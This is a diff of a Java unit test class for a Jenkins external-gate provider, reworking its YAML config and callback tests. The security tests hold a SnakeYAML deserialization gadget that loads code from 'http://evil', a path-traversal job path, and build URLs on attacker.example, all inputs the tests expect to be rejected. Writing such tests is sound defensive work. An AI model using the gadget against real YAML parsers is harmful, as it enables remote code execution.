@@ -20,7 +20,7 @@ class JenkinsExternalGateProviderTest {
 
     private final JenkinsExternalGateProvider provider = new JenkinsExternalGateProvider();
 
-    private static final String VALID_POLLING_YAML = """
+    private static final String VALID_YAML = """
             connection:
               baseUrl: https://jenkins.preview.internal
               username: svc-hgsdlc
@@ -28,16 +28,11 @@ class JenkinsExternalGateProviderTest {
               path: payments/preview-e2e
               parameters:
                 ENVIRONMENT: preview
-            completion:
-              mode: polling
-              timeout: 45m
-              polling:
-                interval: 10s
             """;
 
     @Test
     void rejectsUnknownRootKeysAndOversizedConfig() {
-        String unknownRoot = VALID_POLLING_YAML + "\nextra_key:\n  something: 1\n";
+        String unknownRoot = VALID_YAML + "\nextra_key:\n  something: 1\n";
         assertThatThrownBy(() -> provider.parseAndValidate(unknownRoot))
                 .isInstanceOf(ValidationException.class)
                 .hasMessageContaining("Unknown root key")
@@ -54,7 +49,7 @@ class JenkinsExternalGateProviderTest {
         // retryable=false ведёт в technicalFailure (failure-узел), не в rework
         for (String result : new String[] {"ABORTED", "NOT_BUILT", "SOMETHING_ODD"}) {
             assertThatThrownBy(() -> provider.parseCallback(
-                            provider.parseAndValidate(VALID_POLLING_YAML),
+                            provider.parseAndValidate(VALID_YAML),
                             "{\"building\":false,\"result\":\"" + result + "\"}", "evt"))
                     .isInstanceOf(ExternalGateProviderPort.ProtocolException.class)
                     .satisfies(ex -> assertThat(((ExternalGateProviderPort.ProtocolException) ex).isRetryable())
@@ -63,7 +58,7 @@ class JenkinsExternalGateProviderTest {
         // FAILURE и UNSTABLE остаются бизнес-отказами (rework)
         for (String result : new String[] {"FAILURE", "UNSTABLE"}) {
             var outcome = provider.parseCallback(
-                    provider.parseAndValidate(VALID_POLLING_YAML),
+                    provider.parseAndValidate(VALID_YAML),
                     "{\"building\":false,\"result\":\"" + result + "\"}", "evt");
             assertThat(((ExternalGateProviderPort.CallbackTerminal) outcome).terminal().outcome())
                     .isEqualTo(ExternalGateProviderPort.GateOutcome.REWORK);
@@ -71,21 +66,17 @@ class JenkinsExternalGateProviderTest {
     }
 
     @Test
-    void parsesAndValidatesPollingConfig() {
-        var config = provider.parseAndValidate(VALID_POLLING_YAML);
-        assertThat(config.completionMode()).isEqualTo(ExternalGateCompletionMode.POLLING);
-        assertThat(config.timeout()).isEqualTo(Duration.ofMinutes(45));
-        assertThat(config.pollInterval()).isEqualTo(Duration.ofSeconds(10));
+    void parsesConfigAndRejectsCompletionSectionInYaml() {
+        assertThat(provider.parseAndValidate(VALID_YAML)).isNotNull();
+        // completion-параметры переехали в поля адаптера (БД): секция в YAML — ошибка
+        assertThatThrownBy(() -> provider.parseAndValidate(VALID_YAML + "completion:\n  mode: polling\n"))
+                .isInstanceOf(ValidationException.class)
+                .hasMessageContaining("adapter DB fields, not YAML");
     }
 
     @Test
-    void rejectsInvalidModeAndReservedParameters() {
-        String brokenMode = VALID_POLLING_YAML.replace("mode: polling", "mode: webhook");
-        assertThatThrownBy(() -> provider.parseAndValidate(brokenMode))
-                .isInstanceOf(ValidationException.class)
-                .hasMessageContaining("polling or callback");
-
-        String reserved = VALID_POLLING_YAML.replace("ENVIRONMENT: preview", "HGSDLC_GATE_ID: hack");
+    void rejectsReservedParameters() {
+        String reserved = VALID_YAML.replace("ENVIRONMENT: preview", "HGSDLC_GATE_ID: hack");
         assertThatThrownBy(() -> provider.parseAndValidate(reserved))
                 .isInstanceOf(ValidationException.class)
                 .hasMessageContaining("HGSDLC_");
@@ -93,13 +84,13 @@ class JenkinsExternalGateProviderTest {
 
     @Test
     void buildsNestedJobUrlAndRunContextParameters() {
-        var config = provider.parseAndValidate(VALID_POLLING_YAML);
+        var config = provider.parseAndValidate(VALID_YAML);
         var request = provider.buildTriggerRequest(
                 config,
                 "secret-token",
                 new ExternalGateProviderPort.TriggerContext(
                         UUID.fromString("00000000-0000-0000-0000-000000000001"),
-                        null,
+                        ru.hgd.sdlc.domain.externalgate.ExternalGateCompletionMode.POLLING,
                         null,
                         new ExternalGateProviderPort.RunContextParams(
                                 UUID.fromString("00000000-0000-0000-0000-000000000002"),
@@ -120,24 +111,25 @@ class JenkinsExternalGateProviderTest {
     }
 
     @Test
-    void callbackModeAddsOneTimeTokenToBody() {
-        String yaml = VALID_POLLING_YAML.replace("mode: polling", "mode: callback")
-                .replace("  polling:\n    interval: 10s", "  callback:\n    contextPlacement: body");
+    void callbackModeAddsCallbackUrlWithoutOneTimeToken() {
+        String yaml = VALID_YAML + "callback:\n  contextPlacement: body\n";
         var config = provider.parseAndValidate(yaml);
         var request = provider.buildTriggerRequest(
                 config, "s", new ExternalGateProviderPort.TriggerContext(
                         UUID.fromString("00000000-0000-0000-0000-000000000003"),
+                        ru.hgd.sdlc.domain.externalgate.ExternalGateCompletionMode.CALLBACK,
                         "https://hgsdlc.internal/api/external-gates/callback/jenkins",
-                        "one-time-token",
                         new ExternalGateProviderPort.RunContextParams(null, "main", Map.of())));
         assertThat(request.body())
                 .contains("HGSDLC_GATE_ID=00000000-0000-0000-0000-000000000003")
-                .contains("HGSDLC_CALLBACK_TOKEN=one-time-token");
+                .contains("HGSDLC_CALLBACK_URL=");
+        // одноразовый токен упразднён: авторизация колбека — API-ключ адаптера
+        assertThat(request.body()).doesNotContain("HGSDLC_CALLBACK_TOKEN");
     }
 
     @Test
     void triggerOutcomeClassifiesAuthAndUnavailable() {
-        var config = provider.parseAndValidate(VALID_POLLING_YAML);
+        var config = provider.parseAndValidate(VALID_YAML);
         assertThat(provider.parseTriggerResponse(config,
                         new ExternalGateProviderPort.ExternalGateHttpResponse(201,
                                 Map.of("Location", "https://j/queue/item/487/"), null))
@@ -152,7 +144,7 @@ class JenkinsExternalGateProviderTest {
 
     @Test
     void pollOutcomeCoversQueuePendingExecutableAndTerminalResults() {
-        var config = provider.parseAndValidate(VALID_POLLING_YAML);
+        var config = provider.parseAndValidate(VALID_YAML);
         assertThat(provider.parsePollResponse(config, response(200, """
                 {"id": 487, "cancelled": false, "why": "waiting", "executable": null}
                 """))).isInstanceOf(ExternalGateProviderPort.PollPending.class);
@@ -189,20 +181,18 @@ class JenkinsExternalGateProviderTest {
         // YAML-инъекция: произвольные теги SafeConstructor отвергает
         assertThatThrownBy(() -> provider.parseAndValidate(
                 "connection:\n  baseUrl: http://j\n  username: u\njob:\n  path: a/b\n"
-                        + "completion:\n  mode: polling\n  timeout: 5m\n  polling:\n    interval: 10s\n"
                         + "extra: !!javax.script.ScriptEngineManager [!!java.net.URL [\"http://evil\"]]\n"))
                 .isInstanceOf(ru.hgd.sdlc.domain.shared.ValidationException.class);
         // job.path с traversal отклоняется (защита от выхода за пределы джобы)
         assertThatThrownBy(() -> provider.parseAndValidate(
-                "connection:\n  baseUrl: http://j\n  username: u\njob:\n  path: ../other/job\n"
-                        + "completion:\n  mode: polling\n  timeout: 5m\n  polling:\n    interval: 10s\n"))
+                "connection:\n  baseUrl: http://j\n  username: u\njob:\n  path: ../other/job\n"))
                 .isInstanceOf(ru.hgd.sdlc.domain.shared.ValidationException.class)
                 .hasMessageContaining("plain folder/job path");
     }
 
     @Test
     void callbackParsingIgnoresProgressAndMapsFailureToRework() {
-        var config = provider.parseAndValidate(VALID_POLLING_YAML);
+        var config = provider.parseAndValidate(VALID_YAML);
         assertThat(provider.parseCallback(config, "{\"building\": true}", "e1"))
                 .isInstanceOf(ExternalGateProviderPort.CallbackIgnored.class);
 
@@ -216,7 +206,7 @@ class JenkinsExternalGateProviderTest {
 
     @Test
     void decisionUsesTestReportCountsForReworkReason() throws Exception {
-        var config = provider.parseAndValidate(VALID_POLLING_YAML);
+        var config = provider.parseAndValidate(VALID_YAML);
         var terminal = new ExternalGateProviderPort.TerminalResult(
                 ExternalGateProviderPort.GateOutcome.REWORK, "FAILURE", 1924,
                 "https://jenkins/job/payments/job/preview-e2e/1924/");
@@ -240,7 +230,7 @@ class JenkinsExternalGateProviderTest {
 
     @Test
     void evidenceRequestsRejectForeignBuildUrlAndRebuildFromNumber() {
-        var config = provider.parseAndValidate(VALID_POLLING_YAML);
+        var config = provider.parseAndValidate(VALID_YAML);
         var terminal = new ExternalGateProviderPort.TerminalResult(
                 ExternalGateProviderPort.GateOutcome.REWORK, "FAILURE", 7,
                 "https://attacker.example/job/x/7/");
@@ -257,7 +247,7 @@ class JenkinsExternalGateProviderTest {
 
     @Test
     void evidenceRequestsDroppedWhenForeignUrlAndNoBuildNumber() {
-        var config = provider.parseAndValidate(VALID_POLLING_YAML);
+        var config = provider.parseAndValidate(VALID_YAML);
         var terminal = new ExternalGateProviderPort.TerminalResult(
                 ExternalGateProviderPort.GateOutcome.REWORK, "FAILURE", null,
                 "https://attacker.example/job/x/7/");
@@ -266,7 +256,7 @@ class JenkinsExternalGateProviderTest {
 
     @Test
     void decisionDoesNotExposeForeignBuildUrl() throws Exception {
-        var config = provider.parseAndValidate(VALID_POLLING_YAML);
+        var config = provider.parseAndValidate(VALID_YAML);
         // javascript:-ссылка из внешнего ответа не должна доехать до step_summary
         var terminal = new ExternalGateProviderPort.TerminalResult(
                 ExternalGateProviderPort.GateOutcome.REWORK, "UNSTABLE", 33,
